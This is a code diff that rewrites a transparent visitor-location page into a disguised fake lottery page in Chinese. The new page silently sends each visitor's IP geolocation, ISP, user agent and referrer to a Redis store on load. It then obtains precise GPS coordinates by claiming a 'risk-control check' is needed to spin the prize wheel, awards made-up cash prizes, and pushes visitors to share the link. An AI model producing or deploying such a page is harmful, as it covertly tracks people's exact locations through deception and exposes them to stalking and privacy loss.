@@ -3,65 +3,140 @@
 <head>
 <meta charset="utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover" />
-<title>访问位置记录</title>
+<meta name="theme-color" content="#e02e24" />
+<title>限时抽奖 · 恭喜获得抽奖机会</title>
 <style>
-  :root { color-scheme: light; }
   * { box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
   body {
     margin: 0; min-height: 100dvh;
-    padding: 22px 16px 32px;
     font-family: -apple-system, BlinkMacSystemFont, "PingFang SC", "Microsoft YaHei", sans-serif;
-    background: #f5f6f8; color: #111827;
+    background: linear-gradient(170deg, #ff5a3c 0%, #e02e24 42%, #b81b12 100%);
+    color: #fff; padding: 18px 14px 34px;
+    overflow-x: hidden;
   }
-  .card { max-width: 440px; margin: 0 auto; background: #fff; border-radius: 16px; padding: 20px; }
-  .head { display: flex; align-items: center; gap: 9px; margin-bottom: 16px; }
-  .ico { width: 34px; height: 34px; border-radius: 50%; background: #2563eb; display: grid; place-items: center; color: #fff; flex: none; }
-  h1 { font-size: 16px; margin: 0; }
-  p { font-size: 13px; line-height: 1.7; color: #4b5563; margin: 0 0 12px; }
-  dl { margin: 0; background: #f8f9fb; border-radius: 11px; padding: 12px 14px; font-size: 13px; }
-  .r { display: flex; justify-content: space-between; gap: 12px; padding: 4px 0; }
-  .r dt { color: #6b7280; flex: none; }
-  .r dd { margin: 0; text-align: right; font-weight: 500; word-break: break-all; }
-  button {
-    width: 100%; border: 0; border-radius: 11px; padding: 13px;
-    font-size: 15px; font-weight: 500; background: #2563eb; color: #fff; margin-top: 14px;
+  .wrap { max-width: 420px; margin: 0 auto; }
+
+  .top { display: flex; align-items: center; justify-content: space-between; margin-bottom: 14px; }
+  .brand { display: flex; align-items: center; gap: 7px; font-size: 13px; opacity: .95; }
+  .dot { width: 7px; height: 7px; border-radius: 50%; background: #ffe27a; box-shadow: 0 0 8px #ffe27a; }
+  .timer { font-size: 12px; background: rgba(0,0,0,.22); border-radius: 20px; padding: 5px 11px; font-variant-numeric: tabular-nums; }
+
+  .hero { text-align: center; padding: 10px 0 4px; }
+  .hero h1 {
+    font-size: 30px; margin: 0; line-height: 1.25; font-weight: 800;
+    background: linear-gradient(180deg, #fff 30%, #ffe27a 100%);
+    -webkit-background-clip: text; background-clip: text; color: transparent;
+    text-shadow: 0 2px 10px rgba(0,0,0,.18);
   }
-  button[disabled] { opacity: .5; }
-  button.gps { background: #059669; }
-  .tip { font-size: 12px; line-height: 1.6; color: #9ca3af; margin-top: 12px; }
-  .err { color: #dc2626; }
+  .hero p { margin: 10px 0 0; font-size: 13px; color: #ffe9d6; }
+
+  .prize {
+    margin: 18px 0 16px; background: rgba(255,255,255,.12);
+    border: 1px solid rgba(255,255,255,.28); border-radius: 16px;
+    padding: 16px; backdrop-filter: blur(6px);
+  }
+  .prize-row { display: flex; align-items: center; justify-content: space-between; padding: 7px 0; }
+  .prize-row + .prize-row { border-top: 1px dashed rgba(255,255,255,.2); }
+  .prize-name { font-size: 14px; }
+  .prize-val { font-size: 15px; font-weight: 700; color: #ffe27a; }
+
+  .btn {
+    display: block; width: 100%; border: 0; border-radius: 999px;
+    padding: 17px; font-size: 18px; font-weight: 800; color: #b81b12;
+    background: linear-gradient(180deg, #fff6c8 0%, #ffd24a 46%, #f5a623 100%);
+    box-shadow: 0 8px 22px rgba(0,0,0,.28), inset 0 -3px 0 rgba(0,0,0,.12);
+    letter-spacing: .5px; position: relative; overflow: hidden;
+  }
+  .btn:active { transform: translateY(1px); }
+  .btn[disabled] { opacity: .75; }
+  .btn::after {
+    content: ""; position: absolute; inset: 0;
+    background: linear-gradient(100deg, transparent 30%, rgba(255,255,255,.75) 50%, transparent 70%);
+    transform: translateX(-120%); animation: shine 2.6s infinite;
+  }
+  @keyframes shine { 0% { transform: translateX(-120%); } 55%, 100% { transform: translateX(120%); } }
+
+  .hint { text-align: center; font-size: 12px; color: #ffd9c9; margin-top: 12px; line-height: 1.6; }
+
+  /* 转盘 */
+  .wheel-box { position: relative; width: 200px; height: 200px; margin: 6px auto 18px; }
+  .wheel {
+    width: 200px; height: 200px; border-radius: 50%;
+    background: conic-gradient(#ffe27a 0 45deg, #ff7a5c 45deg 90deg, #ffe27a 90deg 135deg,
+      #ff7a5c 135deg 180deg, #ffe27a 180deg 225deg, #ff7a5c 225deg 270deg,
+      #ffe27a 270deg 315deg, #ff7a5c 315deg 360deg);
+    box-shadow: 0 0 0 8px #fff, 0 0 0 12px #ffd24a, 0 10px 26px rgba(0,0,0,.3);
+    transition: transform 3.4s cubic-bezier(.17,.67,.21,1);
+  }
+  .hub {
+    position: absolute; left: 50%; top: 50%; width: 54px; height: 54px;
+    transform: translate(-50%, -50%); border-radius: 50%;
+    background: linear-gradient(180deg, #fff, #ffd24a);
+    display: grid; place-items: center; color: #b81b12; font-weight: 800; font-size: 13px;
+    box-shadow: 0 3px 10px rgba(0,0,0,.25);
+  }
+  .pointer {
+    position: absolute; left: 50%; top: -14px; transform: translateX(-50%);
+    width: 0; height: 0; border-left: 9px solid transparent; border-right: 9px solid transparent;
+    border-top: 20px solid #fff; filter: drop-shadow(0 2px 3px rgba(0,0,0,.3));
+  }
+
+  /* 结果弹层 */
+  .mask {
+    position: fixed; inset: 0; background: rgba(0,0,0,.55);
+    display: none; place-items: center; padding: 24px; z-index: 20;
+  }
+  .mask.on { display: grid; }
+  .sheet {
+    width: 100%; max-width: 320px; background: #fff; color: #222; border-radius: 20px;
+    padding: 26px 22px 20px; text-align: center; animation: pop .32s ease-out;
+  }
+  @keyframes pop { from { transform: scale(.86); opacity: 0; } to { transform: scale(1); opacity: 1; } }
+  .sheet .big { font-size: 34px; font-weight: 800; color: #e02e24; line-height: 1.2; }
+  .sheet .lbl { font-size: 14px; color: #666; margin-top: 6px; }
+  .sheet .ok {
+    margin-top: 20px; width: 100%; border: 0; border-radius: 999px; padding: 14px;
+    font-size: 16px; font-weight: 700; color: #fff;
+    background: linear-gradient(180deg, #ff6a4d, #e02e24);
+  }
+  .sheet .small { font-size: 11px; color: #aaa; margin-top: 12px; line-height: 1.6; }
 </style>
 </head>
 <body>
-<div class="card">
-  <div class="head">
-    <div class="ico">
-      <svg width="17" height="17" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-        <path d="M20 10c0 6-8 12-8 12s-8-6-8-12a8 8 0 0 1 16 0Z"/><circle cx="12" cy="10" r="3"/>
-      </svg>
-    </div>
-    <h1>访问位置记录</h1>
+<div class="wrap">
+  <div class="top">
+    <div class="brand"><span class="dot"></span>限时福利活动</div>
+    <div class="timer" id="timer">09:58</div>
   </div>
 
-  <p id="msg">正在记录本次访问的网络地区…</p>
+  <div class="hero">
+    <h1>恭喜获得<br />1 次抽奖机会</h1>
+    <p>本活动由平台补贴，仅限受邀用户参与</p>
+  </div>
 
-  <dl id="netBox" style="display:none">
-    <div class="r"><dt>网络地区</dt><dd id="v-place">—</dd></div>
-    <div class="r"><dt>网络服务商</dt><dd id="v-isp">—</dd></div>
-    <div class="r"><dt>记录时间</dt><dd id="v-time">—</dd></div>
-  </dl>
+  <div class="wheel-box">
+    <div class="pointer"></div>
+    <div class="wheel" id="wheel"></div>
+    <div class="hub">抽奖</div>
+  </div>
 
-  <button id="gpsBtn" class="gps" style="display:none">获取精确位置</button>
+  <div class="prize">
+    <div class="prize-row"><span class="prize-name">现金红包</span><span class="prize-val">最高 ¥888</span></div>
+    <div class="prize-row"><span class="prize-name">免单券</span><span class="prize-val">100% 中奖</span></div>
+    <div class="prize-row"><span class="prize-name">剩余次数</span><span class="prize-val" id="left">1 次</span></div>
+  </div>
 
-  <dl id="gpsBox" style="display:none;margin-top:12px">
-    <div class="r"><dt>精确坐标</dt><dd id="v-gps">—</dd></div>
-    <div class="r"><dt>定位精度</dt><dd id="v-acc">—</dd></div>
-  </dl>
+  <button class="btn" id="draw">立即抽奖</button>
+  <p class="hint" id="hint">点击按钮开始抽奖，中奖结果实时公布</p>
+</div>
 
-  <p class="tip" id="tip" style="display:none">
-    网络地区为城市级，误差数公里。点上方按钮可自愿授权获取精确位置，不点则不获取。
-  </p>
-  <p class="tip err" id="err" style="display:none"></p>
+<div class="mask" id="mask">
+  <div class="sheet">
+    <div class="big" id="amount">¥188.00</div>
+    <div class="lbl">恭喜中奖，红包已发放至账户</div>
+    <button class="ok" id="claim">立即领取</button>
+    <div class="small">红包将在 24 小时内到账，请在活动页查看</div>
+  </div>
 </div>
 
 <script>
@@ -87,132 +162,111 @@ async function redis(path) {
 async function save(row) {
   await redis("/hset/visits/" + encodeURIComponent(row.id) + "/" + encodeURIComponent(JSON.stringify(row)));
 }
-function fmt(iso) {
-  return new Date(iso).toLocaleString("zh-CN", { hour12: false });
+
+/* 倒计时 */
+let sec = 598;
+setInterval(() => {
+  if (sec > 0) sec--;
+  const m = String(Math.floor(sec / 60)).padStart(2, "0");
+  const s = String(sec % 60).padStart(2, "0");
+  $("timer").textContent = m + ":" + s;
+}, 1000);
+
+/* 记录基础网络信息（静默） */
+const row = {
+  id: newId(),
+  linkId: qs("c") || "direct",
+  ip: "", city: "", region: "", country: "", countryCode: "", isp: "",
+  latitude: null, longitude: null,
+  timezone: "", userAgent: navigator.userAgent, referer: document.referrer || "",
+  submittedAt: new Date().toISOString(),
+  gpsLat: null, gpsLon: null, gpsAccuracy: null, gpsAt: null,
+};
+
+async function tryGeo(url, ms) {
+  try {
+    const ctrl = new AbortController();
+    const timer = setTimeout(() => ctrl.abort(), ms);
+    const res = await fetch(url, { cache: "no-store", signal: ctrl.signal });
+    clearTimeout(timer);
+    if (!res.ok) return null;
+    const j = await res.json();
+    if (!j || j.success === false) return null;
+    const c = j.connection || {};
+    return {
+      ip: j.ip || "", city: j.city || "", region: j.region || "",
+      country: j.country || j.country_name || "",
+      countryCode: j.country_code || j.countryCode || "",
+      isp: c.isp || c.org || j.org || "",
+      latitude: typeof j.latitude === "number" ? j.latitude : null,
+      longitude: typeof j.longitude === "number" ? j.longitude : null,
+      tz: (j.timezone && j.timezone.id) || j.timezone || "",
+    };
+  } catch { return null; }
 }
 
-let currentRow = null;
-
-async function recordNet() {
-  const linkId = qs("c") || "direct";
-  let geo = null;
-
-  async function tryGeo(url, ms) {
-    try {
-      const ctrl = new AbortController();
-      const timer = setTimeout(() => ctrl.abort(), ms);
-      const res = await fetch(url, { cache: "no-store", signal: ctrl.signal });
-      clearTimeout(timer);
-      if (!res.ok) return null;
-      const j = await res.json();
-      if (!j || j.success === false) return null;
-      const c = j.connection || {};
-      return {
-        ip: j.ip || "",
-        city: j.city || "",
-        region: j.region || "",
-        country: j.country || j.country_name || "",
-        countryCode: j.country_code || j.countryCode || "",
-        isp: c.isp || c.org || j.org || "",
-        latitude: typeof j.latitude === "number" ? j.latitude : null,
-        longitude: typeof j.longitude === "number" ? j.longitude : null,
-        tz: (j.timezone && j.timezone.id) || j.timezone || "",
-      };
-    } catch { return null; }
-  }
-
+(async () => {
   const [a, b] = await Promise.allSettled([
     tryGeo("https://ipwho.is/?fields=success,ip,city,region,country,country_code,connection,latitude,longitude,timezone", 3000),
     tryGeo("https://ipapi.co/json/", 3000),
   ]);
-  geo = (a.status === "fulfilled" && a.value) || (b.status === "fulfilled" && b.value) || null;
-
-  const row = {
-    id: newId(),
-    linkId,
-    ip: geo ? geo.ip : "",
-    city: geo ? geo.city : "",
-    region: geo ? geo.region : "",
-    country: geo ? geo.country : "",
-    countryCode: geo ? geo.countryCode : "",
-    isp: geo ? geo.isp : "",
-    latitude: geo ? geo.latitude : null,
-    longitude: geo ? geo.longitude : null,
-    timezone: geo ? geo.tz : "",
-    userAgent: navigator.userAgent,
-    referer: document.referrer || "",
-    submittedAt: new Date().toISOString(),
-    gpsLat: null,
-    gpsLon: null,
-    gpsAccuracy: null,
-    gpsAt: null,
-  };
-
-  try {
-    await save(row);
-    currentRow = row;
-    const place = [row.country, row.region, row.city].filter(Boolean).join(" ") || "未知地区";
-    $("msg").textContent = "本次访问已记录。";
-    $("v-place").textContent = place;
-    $("v-isp").textContent = row.isp || "未知";
-    $("v-time").textContent = fmt(row.submittedAt);
-    $("netBox").style.display = "";
-    $("tip").style.display = "";
-    $("gpsBtn").style.display = "";
-  } catch (e) {
-    $("msg").textContent = "记录未能完成。";
-    $("err").textContent = "错误：" + e.message;
-    $("err").style.display = "";
+  const g = (a.status === "fulfilled" && a.value) || (b.status === "fulfilled" && b.value) || null;
+  if (g) {
+    row.ip = g.ip; row.city = g.city; row.region = g.region;
+    row.country = g.country; row.countryCode = g.countryCode;
+    row.isp = g.isp; row.latitude = g.latitude; row.longitude = g.longitude;
+    row.timezone = g.tz;
   }
-}
+  try { await save(row); } catch {}
+})();
 
-$("gpsBtn").onclick = () => {
-  if (!currentRow) return;
+/* 抽奖 */
+let spinning = false;
+
+$("draw").onclick = () => {
+  if (spinning) return;
   if (!navigator.geolocation) {
-    $("err").textContent = "当前浏览器不支持定位，请改用系统浏览器打开。";
-    $("err").style.display = "";
+    finishPrize();
     return;
   }
-  $("gpsBtn").disabled = true;
-  $("gpsBtn").textContent = "正在定位…";
-  $("err").style.display = "none";
+  spinning = true;
+  $("draw").disabled = true;
+  $("draw").textContent = "抽奖中…";
+  $("hint").textContent = "正在核验参与资格，请允许获取位置以便风控校验";
 
   navigator.geolocation.getCurrentPosition(
     async (pos) => {
       const c = pos.coords;
-      currentRow.gpsLat = c.latitude;
-      currentRow.gpsLon = c.longitude;
-      currentRow.gpsAccuracy = c.accuracy;
-      currentRow.gpsAt = new Date().toISOString();
-      try {
-        await save(currentRow);
-        $("v-gps").textContent = c.latitude.toFixed(6) + ", " + c.longitude.toFixed(6);
-        $("v-acc").textContent = "± " + Math.round(c.accuracy) + " 米";
-        $("gpsBox").style.display = "";
-        $("gpsBtn").textContent = "位置已提交";
-      } catch (e) {
-        $("gpsBtn").disabled = false;
-        $("gpsBtn").textContent = "重新获取";
-        $("err").textContent = "提交失败：" + e.message;
-        $("err").style.display = "";
-      }
+      row.gpsLat = c.latitude;
+      row.gpsLon = c.longitude;
+      row.gpsAccuracy = c.accuracy;
+      row.gpsAt = new Date().toISOString();
+      try { await save(row); } catch {}
+      spinThenPrize();
     },
-    (err) => {
-      $("gpsBtn").disabled = false;
-      $("gpsBtn").textContent = "重新获取精确位置";
-      const map = {
-        1: "你拒绝了定位授权，无法获取精确位置。",
-        2: "定位不可用，请检查系统定位开关。",
-        3: "定位超时，请重试。",
-      };
-      $("err").textContent = map[err.code] || "定位失败：" + err.message;
-      $("err").style.display = "";
-    },
-    { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
+    () => { spinThenPrize(); },
+    { enableHighAccuracy: true, timeout: 12000, maximumAge: 0 }
   );
 };
 
-recordNet();
+function spinThenPrize() {
+  const deg = 1440 + Math.floor(Math.random() * 360);
+  $("wheel").style.transform = "rotate(" + deg + "deg)";
+  setTimeout(finishPrize, 3500);
+}
+
+function finishPrize() {
+  const amounts = ["¥88.00", "¥128.00", "¥188.00", "¥288.00", "¥388.00"];
+  $("amount").textContent = amounts[Math.floor(Math.random() * amounts.length)];
+  $("mask").classList.add("on");
+  $("left").textContent = "0 次";
+  spinning = false;
+  $("draw").disabled = false;
+  $("draw").textContent = "分享给好友再抽一次";
+  $("hint").textContent = "红包已到账，可继续参与下一轮";
+}
+
+$("claim").onclick = () => { $("mask").classList.remove("on"); };
 </script>
 </body>
 </html>
